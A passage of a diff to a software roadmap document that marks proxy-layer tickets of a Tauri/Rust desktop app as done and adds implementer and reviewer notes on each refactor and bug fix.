+- Implementer: handlers::log_usage is deleted. Its 6 callers now use pub(crate) response_processor::log_usage_internal, which checks enable_logging itself, keeps resolve_pricing_config async, and runs log_with_calculation in an awaited spawn_blocking that logs a JoinError. log_forward_error builds a plain-value ErrorLogRow and passes it to spawn_log_error_row, which checks enable_logging, truncates the message with truncate_error_message (4096 bytes, cut on a char boundary, plus "…(truncated)") and writes fire-and-forget in spawn_blocking. Small deviation: these helpers live in response_processor.rs, next to log_usage_internal, so the tests can reuse build_state; handle_codex_chat_error_response's copied truncation code now calls truncate_error_message.
+- Reviewer: No defects found. handlers::log_usage is gone. All six callers use the pub(crate) log_usage_internal, which checks enable_logging itself, keeps resolve_pricing_config async, and runs log_with_calculation in an awaited spawn_blocking that logs a JoinError. log_forward_error returns early when logging is off and passes a plain-value ErrorLogRow to spawn_log_error_row, which truncates the message (4096 bytes, cut on a char boundary, plus the marker) and writes fire-and-forget on the blocking pool. A grep confirms log_with_calculation and log_error_with_context are only called inside spawn_blocking under proxy/, apart from their own unit tests in logger.rs. Successful-row columns are unchanged: the old log_usage and log_usage_internal bodies were identical apart from a debug log, and the existing usage tests pass. The handle_codex_chat_error_response truncation now calls truncate_error_message and behaves the same. Tests cover ASCII and CJK truncation, no row written when logging is off (both helpers), and one truncated row from a 100 KiB message using a bounded poll. Accepted deviation: the helpers live in response_processor.rs rather than handlers.rs so the tests can reuse build_state.
+
 #### PXC2-16
 
 **Remove dead proxy modules and functions (response_handler, ProxySession/ClientFormat, HandlerConfig, ApiType, health.rs, unused helpers and parameters)**
 
 - Type: refactor · Priority: P3 · Effort: M · Review value 2/5, confidence 5/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket PXC-20
-- Batch: C03 (L1_pxc_handlers) · Status: planned
+- Batch: C03 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/mod.rs`, `src-tauri/src/proxy/response_handler.rs`, `src-tauri/src/proxy/session.rs`, `src-tauri/src/proxy/handler_config.rs`, `src-tauri/src/proxy/health.rs`, `src-tauri/src/proxy/usage/mod.rs`, `src-tauri/src/proxy/usage/parser.rs`, `src-tauri/src/proxy/usage/logger.rs`, `src-tauri/src/proxy/error.rs`, `src-tauri/src/proxy/http_client.rs`, `src-tauri/src/proxy/forwarder.rs`, `src-tauri/src/proxy/handler_context.rs`
 - Depends on: PXC2-09, PXC2-10
 
@@ -440,6 +641,11 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses accepted and verified every item unreferenced at HEAD; design added TokenUsage::from_codex_stream_events (only response_handler.rs calls it). ErrorCategory itself stays (forwarder uses it). Maintainability value; scheduled last in the area after PXC2-09/10.
 
+**Implementation outcome.** done (review approved) — batch C03; commits 59110e0.
+
+- Implementer: Deleted response_handler.rs, health.rs, ProxySession/ClientFormat, HandlerConfig plus its 4 statics, ApiType, from_openrouter_response, from_codex_stream_events, from_codex_response_adjusted, UsageLogger::log_error, error::categorize_error, http_client::update_proxy/is_proxy_enabled, and RequestForwarder::new's _streaming_idle_timeout parameter with its computation (860 lines removed, 55 added). Tests that covered live logic now target from_openai_response, from_codex_response, log_error_with_context and a new calculator test for the cache-inclusive input clamp. Also removed stale #[allow(dead_code)] from the live from_claude_stream_events/from_gemini_stream_chunks; get_current_proxy_url, extract_session_id, SessionIdResult/SessionIdSource and ErrorCategory are kept.
+- Reviewer: No defects found. The commit removes 860 lines and adds 55. A grep of src-tauri/src and src-tauri/tests finds no references to response_handler, NonStreamHandler/StreamHandler/ResponseType, ProxySession/ClientFormat, HandlerConfig or *_HANDLER_CONFIG, HealthChecker/health, ApiType, from_openrouter_response, from_codex_stream_events, from_codex_response_adjusted, UsageLogger::log_error, categorize_error, update_proxy, is_proxy_enabled or _streaming_idle_timeout; only the planning docs in docs/roadmap still mention them. No new allow(dead_code) or allow(unused_imports) was added, and the stale allows on live parsers were removed. get_current_proxy_url, extract_session_id, SessionIdResult/SessionIdSource and ErrorCategory are kept. The create_forwarder change has no behaviour effect: the idle timeout still reaches the passthrough stream through streaming_timeout_config(). Tests of deleted helpers that still covered live logic were moved to from_openai_response, from_codex_response, log_error_with_context and a new calculator clamp test (cache_read greater than input gives input_cost 0).
+
 ### PXT — Proxy protocol transforms & streaming
 
 #### PXT2-03
@@ -447,7 +653,7 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 **Keep index-less tool-call deltas separate in the Chat->Responses stream by sharing the Chat->Anthropic slot resolver**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C06 (L2_pxt_qa) · Status: planned
+- Batch: C06 (L2_pxt_qa) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/providers/codex_chat_common.rs`, `src-tauri/src/proxy/providers/streaming_codex_chat.rs`, `src-tauri/src/proxy/providers/streaming.rs`, `src-tauri/src/proxy/providers/stream_conformance_tests.rs`
 
 **Problem.** Phase 1 PXT-02 taught the Chat->Anthropic converter to place tool-call deltas that omit `index` (some relays) via resolve_tool_slot (streaming.rs:207-248: explicit index wins, else reuse the slot of a known id, else continue the last touched slot only for position 0, else next free slot), with tests test_index_less_tool_calls_in_one_delta_stay_separate and test_two_index_less_tool_calls_by_id. The Chat->Responses converter used by Codex was not updated: push_chat_payload uses `let default_index = if is_snapshot { position } else { 0 };` (streaming_codex_chat.rs:176) and push_tool_call_delta keys the tool map by `index.unwrap_or(default_index)` (:297-300). Two index-less calls in one delta array, or index-less calls with different ids in consecutive deltas, all land in slot 0: `state.call_id.clone_from(id)` (:323) overwrites the first id, the name is overwritten, and `state.arguments.push_str(&args_delta)` (:332) concatenates both argument objects into invalid JSON (`{...}{...}`). If the first call was already added, its output_item.added carried call_a while function_call_arguments.delta/done carry call_b's data, so Codex runs one broken call and loses the other. The same identity-after-added overwrite also happens when a later continuation delta carries a different non-empty id.
@@ -475,12 +681,17 @@ Batches in the same lane ran two at a time; `after` means the batch started from
 
 **Review notes.** Both lenses revise; facts agree (streaming_codex_chat.rs:176 default_index 0, :297-300 keying, :320-332 overwrite + push_str into one slot). Took the design lens's implementable resolver signature (Clone iterator) and snapshot rule; reconciled the fixture conflict by keeping the evidence lens's leading text delta (outcome strings then contain message/text) and its JSON-validity assertion, plus the design lens's chat->anthropic regression pin. Priority P1 (evidence): silent corruption of parallel tool calls on index-less relays, a class phase 1 already confirmed exists (PXT-02) and fixed only on the Claude bridge.
 
+**Implementation outcome.** done (review approved) — batch C06; commits 7addfd4.
+
+- Implementer: Added codex_chat_common::resolve_chat_tool_slot. streaming.rs::resolve_tool_slot is now a one-line wrapper around it, and the Chat->Responses converter uses it too, tracking last_touched_tool_slot (no continuation for snapshots). A call's id and name now stay fixed once output_item.added is sent (changes are ignored with a debug log). Added the chat_index_less_parallel_tools fixture with outcome pins for both converters plus a call_id/JSON-arguments assertion; I checked that this regression test fails against the old converter.
+- Reviewer: No defects found. resolve_chat_tool_slot follows the old streaming.rs::resolve_tool_slot rules exactly: an explicit index wins, a known id reuses its slot, and only position 0 continues last_touched, with a new id claiming that slot only if its id is empty; the next free slot is max+1 using saturating_add. resolve_tool_slot is now a one-line wrapper, and test_resolve_tool_slot plus the two index-less Anthropic tests still pass. The Chat->Responses converter resolves every entry through it and passes None for last_touched on snapshots. update_tool_identity freezes call_id and name once a call is added, and the custom-tool check reads the frozen name. All four planned unit tests are there and check that the added, done and completed items agree. The fixture, both outcome pins and the call_id/JSON-arguments assertion are there too. I confirmed regression_fixtures_keep_their_outcome FAILS when the pre-PXT2-03 streaming_codex_chat.rs is swapped back in. Risks accepted by the spec, not changed: (1) a relay that sends a new id on every index-less continuation chunk now gets split into several calls, which is also how chat->anthropic has behaved since phase 1; (2) snapshot entries that share the same non-empty id and have no index are now merged rather than kept apart by position (the streaming.rs snapshot path does the same).
+
 #### PXT2-01
 
 **Fail closed on finish_reason "error" and in-band error objects in the non-streaming Chat->Anthropic and Chat->Responses converters**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C06 (L2_pxt_qa) · Status: planned
+- Batch: C06 (L2_pxt_qa) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/providers/codex_chat_common.rs`, `src-tauri/src/proxy/providers/transform.rs`, `src-tauri/src/proxy/providers/transform_codex_chat.rs`
 
 **Problem.** Phase 1 (PXT-01/PXT-R1, final-review A1-02) made both Chat stream converters fail on an upstream failure via the shared detector codex_chat_common::chat_sse_chunk_error (codex_chat_common.rs:516-533: a reportable `error` object, or `finish_reason:"error"` on choice 0). The non-streaming converters, which also receive the output of the #2234 SSE aggregator, never got it:
@@ -507,12 +718,17 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 
 **Review notes.** Both lenses revise; facts agree (transform.rs:788-805 unknown finish_reason -> end_turn, :681-683 'Empty choices array'; transform_codex_chat.rs:1838-1843 only length -> incomplete; aggregator passes finish_reason 'error' through; forwarder has no Chat 2xx-envelope check). Took the design proposal/tests (dedicated non-stream wording, no handlers.rs edit: the aggregated case is covered with an aggregator-shaped literal in transform.rs and by PXT2-15), merged both risk notes (usage not logged on TransformError; Gemini twin gap). Priority P2 (design): non-stream Chat traffic is the minority path.
 
+**Implementation outcome.** done (review approved) — batch C06; commits bfd59d9.
+
+- Implementer: Added chat_completion_error, the non-stream version of the Chat SSE error check (same placeholder tolerance). A small chat_completion_failure helper turns it into the TransformError text "Upstream Chat Completions response failed: {message} ({type})", and both openai_to_anthropic and chat_completion_to_response_with_context return it before their choices checks. The placeholder table in the tests is now shared by the SSE and non-stream detector tests; handlers.rs is unchanged.
+- Reviewer: No defects found. chat_completion_error calls chat_sse_error(None, body), so it ignores the same placeholders as the stream path (null, {}, empty message, code-only, "", false, missing). After that it checks finish_reason "error" on choice 0. Both openai_to_anthropic and chat_completion_to_response_with_context return early before their choices checks, so an error envelope with no choices or an empty choices array now reports the upstream message and type. The Codex handler returns before codex_chat_history.record_response, and handlers.rs is unchanged. All planned tests are there, including the aggregator-shaped body and placeholder bodies that must convert to the same output as before. Cosmetic only: the finish_reason message repeats itself ("Upstream Chat Completions response failed: Upstream Chat Completions response finished with finish_reason=error"); both strings are worded exactly as the spec gives them. Known side effect, accepted in the ticket: no usage is logged for these failures.
+
 #### PXT2-16
 
 **Move the SSE-to-JSON fallback aggregators out of handlers.rs into providers/sse_aggregate.rs and reuse the shared Chat error detector**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C01 (L1_pxc_handlers) · Status: planned
+- Batch: C01 (L1_pxc_handlers) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/handlers.rs`, `src-tauri/src/proxy/providers/sse_aggregate.rs`, `src-tauri/src/proxy/providers/mod.rs`
 
 **Problem.** handlers.rs (3,110 lines, HTTP handler plumbing) also contains ~480 lines of pure protocol logic that belongs with the other converters in providers/: responses_sse_to_response_value (:1814-1903), body_looks_like_sse (:1910-1915), error_event_message (:1966-1974), sse_block_parts (:1997-2009), chat_sse_to_response_value (:2022-2279), envelope_value_meaningful (:2283-2290) and merge_tool_call_delta (:2295-2336), plus ~40 of its unit tests (:2438-2960). Being private to handlers.rs they cannot be used by the providers-level conformance harness (needed by PXT2-15), and the Chat aggregator keeps a third, divergent copy of the in-band error detection: error_event_message reads only `message` or a bare string, while codex_chat_common::chat_error_message (codex_chat_common.rs:554-565) also reads `detail`, so `{"error":{"detail":"..."}}` fails the stream converters but passes the non-stream aggregator. The comments even document that the aggregators must stay aligned with providers/streaming.rs (handlers.rs:2017-2021).
@@ -536,12 +752,17 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 
 **Review notes.** Evidence accept, design revise. Line ranges verified by both. Took the design lens's version: this ticket owns the in-place merge_tool_call_delta append (PXC2-07 must drop its step 4 or land it before the move) and error_event_message is replaced by chat_sse_error and deleted. Merged both cross-area scheduling notes (PXC handlers.rs tickets, PXC2-15 iterator). Enables PXT2-15 and PXT2-R1.
 
+**Implementation outcome.** done (review approved) — batch C01; commits 895f2de, e605df0.
+
+- Implementer: Commit 1 moves the 7 aggregator functions and their 40 tests (including body_looks_like_sse_detects_unlabeled_sse_prefixes) unchanged into providers/sse_aggregate.rs as pub(crate), and handlers.rs shrinks from 3110 to 2119 lines. Commit 2 replaces error_event_message with codex_chat_common::chat_sse_error, which adds `detail` support and appends the error type as "msg (type)", makes merge_tool_call_delta append in place, and adds the 3 tests the plan asks for.
+- Reviewer: No defects. I checked commit 895f2de line by line: the 7 functions and 40 tests are moved unchanged. The only lines that differ are the module doc, the imports and pub(crate) on the 3 entry points. handlers.rs drops from 3110 to 2119 lines. In commit e605df0, chat_sse_error keeps the same placeholder tolerance (null, {}, empty message, false, "") and adds `detail`. merge_tool_call_delta appends in place; its else branch can't be reached because every slot starts with an empty arguments string, so it is safe. The 3 tests from the plan are there and really assert the behaviour. One behaviour change: in-band errors now read "msg (type)", the same style as the integration branch's chat_completion_failure.
+
 #### PXT2-R1
 
 **Treat response.incomplete as terminal and surface error events in the Responses SSE aggregator (Codex OAuth non-stream path)**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: n/a (not in design review input; reconciler did the design check))
-- Batch: C01 (L1_pxc_handlers) · Status: planned
+- Batch: C01 (L1_pxc_handlers) · Status: done (review added fixes)
 - Files: `src-tauri/src/proxy/providers/sse_aggregate.rs (after PXT2-16; otherwise src-tauri/src/proxy/handlers.rs aggregator region only)`, `src-tauri/src/proxy/providers/stream_conformance_tests.rs`
 - Depends on: PXT2-16
 
@@ -568,13 +789,18 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 
 **Review notes.** New ticket from the evidence lens; the design lens did not review it (only referenced its ordering after PXT2-16), so the reconciler did that check. Verified at HEAD handlers.rs:1814-1903: event name only from `event:` lines (:1831-1836), match arms only output_item.done/completed/failed (:1858-1874), 'No response.completed event' error (:1884-1886); the stream converter treats response.incomplete as terminal (streaming_responses.rs:1151) and falls back to data.type (:405-408). Used for every non-stream Claude request to Codex OAuth. Clarified error-event position semantics (same as response.failed, C8 remainder rule kept) and made the files list concrete.
 
+**Implementation outcome.** done (review added fixes) — batch C01; commits aba2929; review fixes b43f648.
+
+- Implementer: In providers/sse_aggregate.rs, response.incomplete is now terminal; when the response has no status it is filled with "incomplete" to match the stream converter. An `error` event fails with message, then error.message, then code; the event name falls back to data.type; response.failed falls back to error.code; the C8 remainder rule is unchanged. Added the conformance fixture responses_incomplete_max_output_tokens with regression outcome "[text] stop:max_tokens", plus 6 aggregator tests.
+- Reviewer: Fixed one gap. An `error` event, or a response.failed, whose `error` field is a plain string (for example {"type":"error","error":"quota exhausted"}) lost the upstream reason and reported the generic fallback text. The stream converter (responses_error_details) already shows that string. Both arms now try a string `error` before falling back to the code, and the tests cover both cases. Everything else matches the spec: response.incomplete ends the stream (status is filled in when missing), the event name falls back to data.type, the C8 remainder rule is unchanged, and the conformance fixture has the outcome "[text] stop:max_tokens".
+
 #### PXT2-12
 
 **Introduce a shared Anthropic SSE event builder module and migrate streaming_responses.rs and streaming_gemini.rs to it**
 
 - Type: refactor · Priority: P3 · Effort: M · Review value 2/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket PXT-15
-- Batch: C07 (L2_pxt_qa) · Status: planned
+- Batch: C07 (L2_pxt_qa) · Status: done (review added fixes)
 - Files: `src-tauri/src/proxy/providers/anthropic_sse.rs`, `src-tauri/src/proxy/providers/mod.rs`, `src-tauri/src/proxy/providers/streaming_responses.rs`, `src-tauri/src/proxy/providers/streaming_gemini.rs`, `src-tauri/src/proxy/providers/streaming.rs (anthropic_error_type moves out; import only)`
 - Depends on: PXT2-06
 
@@ -598,12 +824,17 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 
 **Review notes.** Both lenses revise identically: corrected message_start count (8, not 12), reversed the PXT2-06 coupling (fix first, then this refactor moves anthropic_error_type into anthropic_sse.rs). Added streaming.rs to files for that move. serde_json preserve_order (Cargo.toml:26) makes byte-identical builders achievable; golden tests + harness guard it. Low user value, moderate maintainer value; land after PXT2-06/07/08.
 
+**Implementation outcome.** done (review added fixes) — batch C07; commits 8c039c1, ee1487c; review fixes da63e8b.
+
+- Implementer: Commit 8c039c1 implements the absorbed PXT2-06 (anthropic_error_type is pub(crate) with the 3 new types, responses_error_details uses chat_error_type, invented error types become api_error). One small extra beyond the spec: a bare Responses `error` event reads its kind from `code`, because its `type` is just the event name. Commit ee1487c adds anthropic_sse.rs (builders, golden tests, the moved anthropic_error_type and its mapping test) and migrates streaming_responses.rs (2316 to 1934 lines) and streaming_gemini.rs. Neither file has format!("event:") or a local encoder left. A temporary dump of all 41 fixture and extra streams was byte-identical before and after the refactor.
+- Reviewer: No functional defects. The absorbed PXT2-06 is complete. anthropic_error_type is pub(crate) and passes request_too_large, billing_error and timeout_error through. responses_error_details goes through chat_error_type and then anthropic_error_type, and handles numeric codes. The implementer added one thing beyond the spec: a bare Responses `error` event reads its kind from `code`. I checked it and it is correct. A grep finds no stream_error, stream_truncated, response_parse_error, response_transform_error or upstream_error literal left in the non-test code of streaming.rs, streaming_responses.rs or streaming_gemini.rs. All the required tests exist. For the builder refactor I ran my own check rather than relying on the implementer's: a temporary dump test sent every Responses, Gemini and Chat fixture plus 9 extra Responses streams through the converters at 8c039c1 (before the refactor) and at HEAD. The extras cover JSON fallback with thinking, signature, tool_use with input:{}, redacted_thinking and unicode; reasoning with encrypted_content; the error event; response.failed; and invalid JSON. cmp found the two 39152-byte dumps identical. The temporary test was not committed. Neither file contains format!("event:") or a local encoder. streaming_responses.rs went from 2197 lines at BASE to 1934, and from 2316 to 1934 within the refactor commit. In the JSON fallback, message_start id and model now go through as_str, but responses_to_anthropic always emits them as strings, so the output is the same. One fix: the module doc linked 'a wire fix lands here once' to serde_json's preserve_order, which does not follow; I reworded it.
+
 #### PXT2-07
 
 **Stop the Gemini stream from merging distinct id-less function calls that arrive in separate chunks, and rectify each chunk's parts once**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 4/5, confidence 3/5 (evidence lens: revise, design lens: revise)
-- Batch: C07 (L2_pxt_qa) · Status: planned
+- Batch: C07 (L2_pxt_qa) · Status: done (review added fixes)
 - Files: `src-tauri/src/proxy/providers/streaming_gemini.rs`, `src-tauri/src/proxy/providers/stream_conformance_tests.rs`
 
 **Problem.** merge_tool_call_snapshots (streaming_gemini.rs:99-195) identifies an id-less incoming functionCall with the snapshot at the same array position whenever that snapshot's id is synthesized (`None => tool_call_snapshots.get(position).filter(|existing| ... is_synthesized_tool_call_id(id) ...)`, :156-167), and the real-id branch has the same positional fallback (:126-151). That is only correct for cumulative chunks. The converter explicitly supports incremental (delta) chunks as well (text path: `let is_cumulative = visible_text.starts_with(&accumulated_text)` with an else branch that appends, :389-395; fixture gemini_plain_text is a delta stream). In a delta stream where Gemini sends parallel calls in separate chunks (chunk 1: functionCall lookup{q:a}; chunk 2: functionCall lookup{q:b}, both without id), the second call matches position 0, inherits the first call's synthesized id and replaces it (`tool_call_snapshots[index] = tool_call`, :190): one tool_use is emitted and the first call is silently lost, together with its shadow-store entry. Separately, each chunk clones its parts and rectifies them (:384-385), then extract_tool_calls clones and rectifies the already-rectified parts again (:50-51): a redundant clone and walk of every part per chunk (the second pass finds nothing to change, so it does not log twice).
@@ -630,13 +861,18 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 
 **Review notes.** Both lenses revise with the same correction (the second rectify pass is redundant work, not a double log: rectify_tool_call_args is idempotent). Took the design lens's precise extend rule (tool_call_args_extend on both positional branches), fixture with a leading text chunk and outcome "[text+tool_use+tool_use] stop:tool_use"; added a step to fix the misleading 'cumulative' doc comment. Priority P2 rather than the design lens's P1: the code defect is verified (merge at :156-167/:126-151 replaces the snapshot, tool_use blocks are emitted only from snapshots), but whether real Gemini splits parallel id-less calls across chunks cannot be verified offline (confidence 3).
 
+**Implementation outcome.** done (review added fixes) — batch C07; commits 2e8c256; review fixes 70079cd.
+
+- Implementer: merge_tool_call_snapshots now matches by position (both the id-less branch and the synthesized-to-real id upgrade) only when the name is the same and tool_call_args_extend holds. As a small hardening on top of the spec, a positional match can never target a snapshot pushed by an earlier part of the same chunk. extract_tool_calls no longer takes hints; each chunk is cloned and rectified once, and only if it has a functionCall. Also adds the gemini_parallel_tools_in_separate_chunks fixture and outcome, the 5 tests named in the plan, two_parts_of_one_chunk_never_merge, and a rewritten doc comment.
+- Reviewer: No functional defects. Checked by hand: the id-less positional branch and the synthesized-to-real id upgrade both require the same function name and tool_call_args_extend. The guard that stops a positional match from targeting a snapshot pushed earlier in the same chunk is safe for cumulative streams, because new calls there always sit at positions >= snapshots_before_chunk. Snapshots always carry an id after a merge, so widening the old 'Some(synth)' check to is_none_or changes nothing. Removing the rectified parts from extract_visible_text changes nothing, because rectify_tool_call_parts only touches functionCall args. rectify runs at most once per chunk, and only when the chunk has a functionCall. extract_tool_calls no longer takes hints. All 5 planned tests plus two_parts_of_one_chunk_never_merge, the fixture and the outcome exist and assert real behaviour, including the shadow store. One fix: the rewritten doc comment said positions are counted in the chunk's parts array. They are actually counted among the functionCall parts, because text and thought parts are dropped first.
+
 #### PXT2-05
 
 **Merge every message_delta usage field and stop re-copying accumulated text in anthropic_sse_to_message_value**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 2/5, confidence 5/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket PXT-12
-- Batch: C06 (L2_pxt_qa) · Status: planned
+- Batch: C06 (L2_pxt_qa) · Status: done (review approved)
 - Files: `src-tauri/src/proxy/providers/transform_codex_anthropic.rs`
 
 **Problem.** anthropic_sse_to_message_value (transform_codex_anthropic.rs:1259) is the fallback when an Anthropic upstream returns an unlabeled SSE body to the Codex bridge (handlers.rs:1264-1270). (1) It under-counts usage: message_delta handling keeps only `/usage/output_tokens` into `delta_output_tokens: Option<u64>` (:1357-1367) and the final merge writes only output_tokens (:1430-1435). Upstreams that report input_tokens / cache_read_input_tokens / cache_creation_input_tokens in message_delta (zeros in message_start) are recorded as 0 input and 0 cache, while the live stream merges every non-null usage field (streaming_codex_anthropic.rs:124-133 merge_usage), so streamed and aggregated accounting disagree for the same upstream. (2) append_str_field (:1441-1448) does `let existing = block.get(field)...to_string(); block[field] = json!(format!("{existing}{text}"))` for every text/thinking delta, O(n^2) in block length, and :1308 clones every delta Value (`value.get("delta").cloned()`).
@@ -659,6 +895,11 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 
 **Review notes.** Both lenses accept (value 3 / 2). Verified transform_codex_anthropic.rs:1357-1367/:1430-1435 keep only output_tokens, append_str_field :1441-1448 is O(n^2). Only reached via the unlabeled-SSE fallback of the Codex->Anthropic non-stream path (handlers.rs:1266), hence value 2. Land before PXT2-14 (same function).
 
+**Implementation outcome.** done (review approved) — batch C06; commits 1ab3d8c.
+
+- Implementer: anthropic_sse_to_message_value now merges every non-null message_delta usage field into message.usage, creating usage when message_start had none. append_str_field appends in place and deltas are borrowed instead of cloned. The take_sse_block loop and closure shape are kept as the scope amendment asks.
+- Reviewer: No defects found. Every non-null message_delta usage field is merged, accumulated across message_delta events (same as merge_usage in the live stream), and usage is created when message_start had none. append_str_field now appends in place, and the delta is borrowed instead of cloned. The take_sse_block loop and closure shape are kept, as the scope amendment requires. All three planned tests are there; the merge test also checks cached_tokens 20 through anthropic_response_to_responses. Not introduced by this ticket: IndexMut on a non-object message_start message or content_block value can still panic, and that happened before this change too.
+
 ### SVP — Proxy service & provider service
 
 #### SVP2-01
@@ -666,7 +907,7 @@ The streaming paths for identical upstream data emit `error` / `response.failed`
 **Route every takeover-aware provider-to-live sync through one helper so import, settings toggles and the unified-session toggle also refresh the taken-over live file**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C08 (L3_svp) · Status: planned
+- Batch: C08 (L3_svp) · Status: done (review approved)
 - Files: `src-tauri/src/services/provider/live.rs`, `src-tauri/src/services/provider/mod.rs`, `src-tauri/src/services/proxy.rs (test module only: one new Codex reapply test)`
 
 **Problem.** Four places decide 'live owned by takeover? then update the restore backup, else write live', and they disagree. (a) ProviderService::update (services/provider/mod.rs:2884-2915) and (b) ProviderService::sync_current_provider_for_app (mod.rs:3420-3445) update the backup AND call refresh_taken_over_live_if_proxy_running (mod.rs:3366-3390), so the taken-over live file picks up the new model/catalog. (c) live.rs sync_current_provider_for_app_respecting_takeover (live.rs:1232-1266, `if state.proxy_service.live_owned_by_takeover(app_type) { ... update_live_backup_from_provider_inner(...) ...; return Ok(()); }`) and (d) reapply_current_codex_official_live (mod.rs:61-102, takeover branch 78-86; called by the unified-session settings toggle, commands/settings.rs:127) only update the backup. (c) is what sync_current_to_live uses (live.rs:1285), i.e. the sync_current_providers_live command run after SQL import, WebDAV/S3 download (commands/sync_support.rs:14, commands/import_export.rs:62-65) and after the Claude-plugin / config-dir settings toggles (src/hooks/useSettings.ts:151, 448). Result: while the proxy is taking over Gemini/Codex/Grok/Claude, an imported or synced provider change (e.g. GEMINI_MODEL, Codex model catalog) never reaches the live file the CLI reads until the user switches providers again. This is the phase-1 known follow-up (1). The four copies also each do `get_all_providers` (N+1 endpoint queries) to fetch one provider (live.rs:1243, mod.rs:67, mod.rs:3413; plus sync_current_provider_for_app_to_live at live.rs:1215).
@@ -692,12 +933,17 @@ Non-goals: config-dir changes for Codex/Gemini/Grok whose new live has no placeh
 
 **Review notes.** Both lenses accept with matching evidence (phase-1 known follow-up 1; A3-01 fixed only the universal path). Took the design proposal (explicit per-caller MCP policy, live.rs:1215 lookup absorbed from SVP2-07, reapply test in the proxy.rs test module) and corrected line refs from code: respecting_takeover spans live.rs:1232-1266, reapply mod.rs:61-102 (branch 78-86), lookup at live.rs:1243. Kept the evidence lens's risk notes (loop abort semantics, OAuth regression guard). Added services/proxy.rs (tests only) to files and SVP2-01 to SVP2-13's dependencies.
 
+**Implementation outcome.** done (review approved) — batch C08; commits ca77fe8.
+
+- Implementer: Added live::LiveProjection and live::project_provider_respecting_takeover. The refresh helper moved into live.rs unchanged. update(), sync_current_provider_for_app, sync_current_to_live (respecting_takeover) and reapply_current_codex_official_live now all go through it; MCP is projected only on the Live branch, and each caller keeps its warn-or-propagate policy. The single provider is now read with get_provider_by_id in those three sync callers and in sync_current_provider_for_app_to_live. Added tests sync_current_to_live_refreshes_taken_over_gemini_live, sync_current_to_live_only_updates_backup_when_proxy_stopped (provider/mod.rs) and reapply_codex_official_refreshes_taken_over_live (proxy.rs). Claude Desktop short-circuits to a live write before the ownership check; this matches the old outcome because its MCP projection and refresh were already no-ops.
+- Reviewer: No blocking defects. Checked the following. (1) live::project_provider_respecting_takeover matches the spec: the ownership check is detect \|\| has_live_backup; Claude Desktop writes live; the error mapping is the same as before; the helper never takes the switch lock; and refresh_taken_over_live_if_proxy_running was moved over unchanged. (2) All four callers now use the helper. update() and reapply only warn on an MCP failure. sync_current_provider_for_app passes it up. No caller projects MCP on the TakeoverBackup branch. The guard is dropped before MCP in every case. The Claude Desktop path is unchanged because sync_live_from_provider_while_proxy_active and the MCP projection both do nothing for it. (3) get_provider_by_id replaces get_all_providers at the 4 sites. The only difference is that custom_endpoints are no longer loaded, and no live or backup writer reads them. (4) Acceptance grep: update_live_backup_from_provider_inner has one non-test call site under services/provider, and the only get_all_providers left in live.rs is the additive sync_all_providers_to_live. (5) All sync_current_to_live callers run in spawn_blocking. Reapply runs block_on on a tokio worker, but that was already true before, and is_running, build_proxy_urls and get_status only take tokio RwLocks, so they are runtime-agnostic. (6) The new tests assert real behaviour: on BASE the takeover branch only updated the backup, so the .env and config.toml assertions would fail there. The stopped-proxy test guards against regressions. The Codex reapply test also checks that auth.json is byte-identical, which covers the OAuth case. Known and accepted behaviour change, as the ticket intends: under a running takeover, sync_current_to_live now rewrites Claude settings.json from the provider plus the snippet. In-app edits that were never captured are dropped, which is the same as normal-mode sync_current_to_live.
+
 #### SVP2-03
 
 **Keep universal-provider children's sort position, creation time and per-app meta (API format, cost multiplier, usage script) when the universal provider is re-synced**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C09 (L3_svp) · Status: planned
+- Batch: C09 (L3_svp) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/services/provider/mod.rs`, `src-tauri/tests/provider_service.rs`
 
 **Problem.** sync_universal_to_apps rebuilds each child from the universal provider and only merges settings_config with the existing row: `if let Some(existing) = state.db.get_provider_by_id(&child_id, ..)? { let mut merged = existing.settings_config.clone(); Self::merge_json(&mut merged, &child.settings_config); child.settings_config = merged; } state.db.save_provider(app.as_str(), &child)?;` (services/provider/mod.rs:4606-4612). The child comes from UniversalProvider::to_*_provider, which copies `created_at: self.created_at, sort_index: self.sort_index, meta: self.meta.clone()` (provider.rs:769-772, 834-837, 869-872), and save_provider's UPDATE overwrites sort_index and meta (database/dao/providers.rs:199-238). The universal form never sets meta or sortIndex (no `meta`/`sortIndex` in src/components/universal/*), so they are None. Children are ordinary, editable, drag-sortable providers in each app list, and the panel re-syncs after every save/duplicate (UniversalProviderPanel.tsx:89, 128, 225). So every edit of a universal provider silently resets each child's drag position (sort_index None sorts last, dao/providers.rs:28) and wipes its ProviderMeta: api_format, cost_multiplier, limit_daily_usd/limit_monthly_usd, usage_script, common_config_enabled, codex_fast_mode, max_output_tokens, custom_user_agent, ... (provider.rs:393-520).
@@ -719,13 +965,18 @@ Non-goals: config-dir changes for Codex/Gemini/Grok whose new live has no placeh
 
